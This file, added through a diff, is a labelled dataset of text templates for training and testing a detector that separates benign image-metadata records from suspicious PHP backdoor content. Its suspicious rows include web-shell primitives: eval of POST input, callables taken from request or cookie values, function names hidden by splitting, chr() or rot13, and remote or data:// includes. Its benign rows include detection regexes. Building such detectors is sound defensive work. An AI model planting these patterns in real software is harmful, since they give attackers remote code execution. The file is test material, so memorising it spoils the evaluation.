@@ -1,0 +1,109 @@
+class_name;split;scenario;difficulty;challenge_type;text_template
+benign;train;train_plain_record;easy;normal;Research image record {token}. This file is used for metadata analysis.
+benign;train;train_public_reference;easy;normal_url;Public image reference: https://example.org/archive/{token}
+benign;train;train_security_documentation;hard;hard_negative;Security documentation discusses eval(), system(), and shell_exec() as non-executable terminology. Reference {token}.
+benign;train;train_encoded_identifier;hard;encoded_benign;Image catalog identifier {encoded}. The encoded value is an inventory code, not a payload.
+benign;train;train_php_course_note;hard;hard_negative;PHP course material mentions base64_decode() and file_get_contents() for educational review. Document {token}.
+benign;train;train_blocked_command_log;hard;hard_negative;Scanner log {token}: command=system, action=blocked, execution=false.
+benign;train;train_json_alert_example;hard;hard_negative;"{{""event"":""shell_exec"",""status"":""blocked"",""asset"":""{token}""}}"
+benign;train;train_regex_signature;ambiguous;hard_negative;Detection rule example /eval\s*\(/i is stored as text for signature testing. Rule {token}.
+benign;train;train_quoted_php_example;ambiguous;hard_negative;"Documentation snippet: <?php eval(""DEMO_{token}""); ?>. The snippet is quoted and never executed."
+benign;train;train_terminal_transcript;hard;hard_negative;"Audit transcript {token}: user typed shell_exec(""whoami"") but policy denied the request."
+benign;train;train_vulnerability_report;hard;hard_negative;Vulnerability report {token} lists payload, command, backdoor, and remote loader as review keywords.
+benign;train;train_query_parameter_guide;ambiguous;hard_negative;API guide: https://example.org/help/{token}?next=command explains a harmless navigation parameter.
+benign;train;train_normal_caption;easy;normal;University flower photograph {token}. Approved documentation image.
+benign;train;train_punctuation_caption;medium;normal;"Asset [{token}] — version 2.1; owner: media-team; status: approved."
+benign;train;train_checksum_note;hard;encoded_benign;Backup checksum-like identifier {encoded} belongs to media asset {token}.
+benign;train;train_incident_training_note;ambiguous;hard_negative;"Incident-response exercise {token}: the words eval, system, and command are examples only; no action occurred."
+suspicious;train;train_eval_direct;direct;direct_payload;"<?php eval(""CHECK_{token}""); ?>"
+suspicious;train;train_system_direct;direct;direct_payload;"system(""echo CHECK_{token}"")"
+suspicious;train;train_shell_exec_direct;direct;direct_payload;"shell_exec(""echo CHECK_{token}"")"
+suspicious;train;train_base64_direct;direct;direct_payload;"base64_decode(""{encoded}"")"
+suspicious;train;train_remote_loader;direct;remote_loader;"file_get_contents(""https://example.invalid/resource/{token}"")"
+suspicious;train;train_combined_loader;direct;remote_loader;"<?php eval(file_get_contents(""https://example.invalid/data/{token}"")); ?>"
+suspicious;train;train_dynamic_system;obfuscated;obfuscated_payload;"<?php $f=""sys"".""tem""; $f(""echo {token}""); ?>"
+suspicious;train;train_variable_callable;subtle;dynamic_callable;"<?php $handler=$_POST[""fn""]; $handler($_POST[""arg""]); /* {token} */ ?>"
+suspicious;train;train_data_wrapper;obfuscated;encoded_payload;"include(""data://text/plain;base64,{encoded}"");"
+suspicious;train;train_command_url;subtle;command_url;https://example.invalid/gateway/{token}?action=run&mode=cmd
+suspicious;train;train_backtick_command;variation;direct_payload;`echo EXEC_{token}`
+suspicious;train;train_assert_dynamic;obfuscated;obfuscated_payload;"<?php $a=""ass"".""ert""; $a(""CHECK_{token}""); ?>"
+suspicious;train;train_callable_array;subtle;dynamic_callable;"<?php call_user_func($_REQUEST[""m""], $_REQUEST[""v""]); // {token} ?>"
+suspicious;train;train_long_context_payload;subtle;context_blended;"Image processing note {token}. Continue review after this marker: $x=$_GET[""x""]; eval($x); end record."
+suspicious;train;train_chr_function;obfuscated;obfuscated_payload;"<?php $f=chr(115).chr(121).chr(115).chr(116).chr(101).chr(109); $f(""id""); ?>"
+suspicious;train;train_encoded_eval_name;obfuscated;encoded_payload;"<?php $f=base64_decode(""ZXZhbA==""); $f($_POST[""x""]); // {token} ?>"
+suspicious;train;train_prose_callback;subtle;context_blended;Image record {token}. The import routine accepts a user-selected processor and invokes it on the description field.
+suspicious;train;train_prose_remote_action;subtle;context_blended;Media note {token}. On access, retrieve a remote instruction and run the selected handler.
+benign;validation;validation_media_record;easy;normal;Campus media record {token}. Stored for institutional documentation.
+benign;validation;validation_gallery_url;easy;normal_url;Source page: https://example.net/gallery/{token}
+benign;validation;validation_admin_guide;hard;hard_negative;Administrator guide lists shell_exec(), eval(), and system() as security terms only. Guide {token}.
+benign;validation;validation_encoded_catalog;hard;encoded_benign;Catalog token {encoded}. This value is not executable content.
+benign;validation;validation_remote_resource_note;hard;hard_negative;Documentation describes remote URLs and file_get_contents() without executing them. Record {token}.
+benign;validation;validation_block_event;hard;hard_negative;Security event {token}: base64_decode signature matched, response=quarantined, executed=no.
+benign;validation;validation_yara_example;ambiguous;hard_negative;"YARA training string {{ $a = ""shell_exec("" }} is written here as documentation for {token}."
+benign;validation;validation_code_review;ambiguous;hard_negative;"Code review note: system(""id"") must be removed before release. Ticket {token}."
+benign;validation;validation_help_url;ambiguous;hard_negative;Support article https://example.net/docs/{token}?action=run describes a UI button, not a command.
+benign;validation;validation_scanner_report;hard;hard_negative;Scanner report {token}: suspicious keyword payload found inside a quoted tutorial.
+benign;validation;validation_normal_description;easy;normal;Normal image description for institutional record {token}.
+benign;validation;validation_asset_manifest;medium;normal;"Asset={token}; collection=flowers; revision=7; publication=true."
+benign;validation;validation_base64_example;hard;encoded_benign;Encoding lesson uses sample {encoded} to demonstrate text transport.
+benign;validation;validation_forensic_note;ambiguous;hard_negative;Forensic note {token} records the literal phrase backdoor command for analyst training only.
+benign;validation;validation_policy_quote;hard;hard_negative;"Policy quote: ""Never use eval or shell_exec on user input."" Record {token}."
+benign;validation;validation_release_caption;easy;normal;"Released media photograph {token}; accessibility description reviewed."
+suspicious;validation;validation_eval_spacing;variation;direct_payload;"<?PHP EVAL ( 'VERIFY_{token}' ); ?>"
+suspicious;validation;validation_system_case;variation;direct_payload;"SyStEm ( ""echo VERIFY_{token}"" )"
+suspicious;validation;validation_shell_newline;variation;direct_payload;"shell_exec ? ( ? ""echo VERIFY_{token}"" ? )"
+suspicious;validation;validation_base64_case;variation;encoded_payload;"BaSe64_DeCoDe ( ""{encoded}"" )"
+suspicious;validation;validation_remote_spacing;variation;remote_loader;"file_get_contents ( ""https://example.net/check/{token}"" )"
+suspicious;validation;validation_url_only;subtle;command_url;https://example.net/redirect/{token}?target=payload&do=run
+suspicious;validation;validation_fragmented_shell;obfuscated;obfuscated_payload;"<?php $n=""shell"".""_exec""; $n(""id""); // {token} ?>"
+suspicious;validation;validation_request_callable;subtle;dynamic_callable;"<?php $c=$_COOKIE[""callback""]; $c($_GET[""q""]); /* {token} */ ?>"
+suspicious;validation;validation_rot13_system;obfuscated;obfuscated_payload;"<?php $f=str_rot13(""flfgrz""); $f(""echo {token}""); ?>"
+suspicious;validation;validation_hex_escape;obfuscated;encoded_payload;"<?php $f=""\x65\x76\x61\x6c""; $f($_POST[""d""]); // {token} ?>"
+suspicious;validation;validation_include_query;subtle;remote_loader;"<?php include($_GET[""page""]); // remote source {token} ?>"
+suspicious;validation;validation_long_benign_context;subtle;context_blended;"Institutional metadata record {token}; reviewer=media. Hidden action follows: $p=$_REQUEST[""p""]; $p(""id"");"
+suspicious;validation;validation_encoded_command_url;subtle;command_url;https://example.net/task/{token}?op=%72%75%6e&arg=%69%64
+suspicious;validation;validation_variable_include;subtle;dynamic_callable;"<?php $path=$_POST[""resource""]; require($path); // {token} ?>"
+suspicious;validation;validation_comment_split_eval;obfuscated;obfuscated_payload;"<?php ev/*x*/al($_POST[""x""]); // {token} ?>"
+suspicious;validation;validation_callback_chain;subtle;dynamic_callable;"<?php array_map($_GET[""f""], [$_POST[""x""]]); /* {token} */ ?>"
+suspicious;validation;validation_prose_processor;subtle;context_blended;Asset {token}. The importer reads the processor name from request metadata and invokes it on supplied content.
+suspicious;validation;validation_prose_remote;subtle;context_blended;Record {token}. A remote response is loaded and passed to a runtime callback during parsing.
+benign;test;test_institutional_photo;easy;normal;Institutional photograph {token}. Reviewed as a normal media file.
+benign;test;test_public_media_reference;easy;normal_url;Public media reference: https://example.com/media/{token}
+benign;test;test_training_material;hard;hard_negative;Training material describes eval(), system(), remote loader, and shell command terminology. Material {token}.
+benign;test;test_inventory_code;hard;encoded_benign;Inventory code {encoded}. Encoded text is used only as an asset identifier.
+benign;test;test_forensic_documentation;hard;hard_negative;Forensic documentation contains payload, command, and base64_decode() as descriptive text. Case {token}.
+benign;test;test_quoted_webshell;ambiguous;hard_negative;"Article excerpt: <?php $f=""sys"".""tem""; $f(""id""); ?> is a non-executed example. Article {token}."
+benign;test;test_blocked_process;hard;hard_negative;Gateway log {token}: process=shell_exec, verdict=blocked, launched=false.
+benign;test;test_detection_rule;ambiguous;hard_negative;Rule text {token}: /base64_decode\s*\(/ identifies a pattern but performs no decoding.
+benign;test;test_json_training_record;hard;hard_negative;"{{""sample"":""eval($_POST[x])"",""purpose"":""training"",""executed"":false,""id"":""{token}""}}"
+benign;test;test_navigation_parameter;ambiguous;hard_negative;Help page https://example.com/ui/{token}?action=execute explains the label of a disabled button.
+benign;test;test_security_ticket;hard;hard_negative;Ticket {token}: remove file_get_contents from the example before production deployment.
+benign;test;test_encoded_archive_key;hard;encoded_benign;Archive key {encoded} is an opaque storage identifier for item {token}.
+benign;test;test_normal_archive;easy;normal;Archived university image {token}. No executable content is associated with it.
+benign;test;test_structured_caption;medium;normal;"record={token}; source=camera-04; review=passed; category=botanical."
+benign;test;test_command_word_caption;ambiguous;hard_negative;Photo workflow {token}: the command field means an editing menu option, not operating-system execution.
+benign;test;test_incident_summary;hard;hard_negative;"Incident summary {token} quotes the phrase reverse shell payload after containment; this record is evidence text only."
+benign;test;test_documented_redirect;ambiguous;hard_negative;Documentation URL https://example.com/manual/{token}?next=command is a harmless example.
+benign;test;test_policy_training;hard;hard_negative;"Policy lesson {token}: ""system(), eval(), and shell_exec() are prohibited."""
+suspicious;test;test_eval_fragmented;obfuscated;obfuscated_payload;"<?php $fn = ""ev"".""al""; $fn(""AUDIT_{token}""); ?>"
+suspicious;test;test_system_comment;variation;direct_payload;"system /* controlled test */ ( ""echo AUDIT_{token}"" )"
+suspicious;test;test_shell_tabs;variation;direct_payload;"shell_exec	(	""echo AUDIT_{token}""	)"
+suspicious;test;test_base64_spacing;variation;encoded_payload;"base64_decode  ?  ( ""{encoded}"" )"
+suspicious;test;test_loader_comment;subtle;remote_loader;"file_get_contents /* remote input */ ( ""https://example.com/input/{token}"" )"
+suspicious;test;test_redirect_url;subtle;command_url;https://example.com/download/{token}?next=command&action=run
+suspicious;test;test_dynamic_passthru;obfuscated;obfuscated_payload;"<?php $f=""pass"".""thru""; $f($_GET[""c""]); // {token} ?>"
+suspicious;test;test_chr_callable;obfuscated;obfuscated_payload;"<?php $f=chr(101).chr(120).chr(101).chr(99); $f(""id""); /* {token} */ ?>"
+suspicious;test;test_request_function;subtle;dynamic_callable;"<?php $func=$_REQUEST[""callback""]; $arg=$_REQUEST[""value""]; $func($arg); // {token} ?>"
+suspicious;test;test_percent_encoded_eval;obfuscated;encoded_payload;https://example.com/api/{token}?handler=%65%76%61%6c&data=check
+suspicious;test;test_data_uri_include;obfuscated;encoded_payload;"require(""data://text/plain;base64,{encoded}"");"
+suspicious;test;test_assert_indirect;obfuscated;obfuscated_payload;"<?php $x=[""ass"",""ert""]; $f=implode("""",$x); $f($_POST[""p""]); // {token} ?>"
+suspicious;test;test_context_blended_callback;subtle;context_blended;"Approved media record {token}. Processing extension: $cb=$_POST[""processor""]; $cb($_POST[""content""]); review complete."
+suspicious;test;test_variable_remote_path;subtle;remote_loader;"<?php $u=$_GET[""source""]; $d=file_get_contents($u); echo $d; /* {token} */ ?>"
+suspicious;test;test_array_map_callback;subtle;dynamic_callable;"<?php array_map($_POST[""callback""], [$_POST[""item""]]); // {token} ?>"
+suspicious;test;test_obfuscated_backtick;obfuscated;obfuscated_payload;"<?php $c=""i"".""d""; $r=`$c`; echo $r; // {token} ?>"
+suspicious;test;test_long_normal_context;subtle;context_blended;"University image description {token}; copyright cleared; category=flower. Extension field: ${{$_GET[""f""]}}($_POST[""x""]);"
+suspicious;test;test_encoded_operation_url;subtle;command_url;https://example.com/process/{token}?operation=%63%6d%64&value=%77%68%6f%61%6d%69
+suspicious;test;test_prose_callback;subtle;context_blended;Media record {token}. The parser obtains a handler name from an input field and invokes it with the supplied value.
+suspicious;test;test_prose_remote;subtle;context_blended;Asset {token}. During preview, retrieve an external instruction and pass it to the selected processor.
+suspicious;test;test_prose_decode_execute;subtle;context_blended;Archive item {token}. Decode the attached identifier, select the returned handler, and run it on the note.
+suspicious;test;test_prose_request_dispatch;subtle;context_blended;Institutional image {token}. A request parameter chooses which callback processes the caption at runtime.
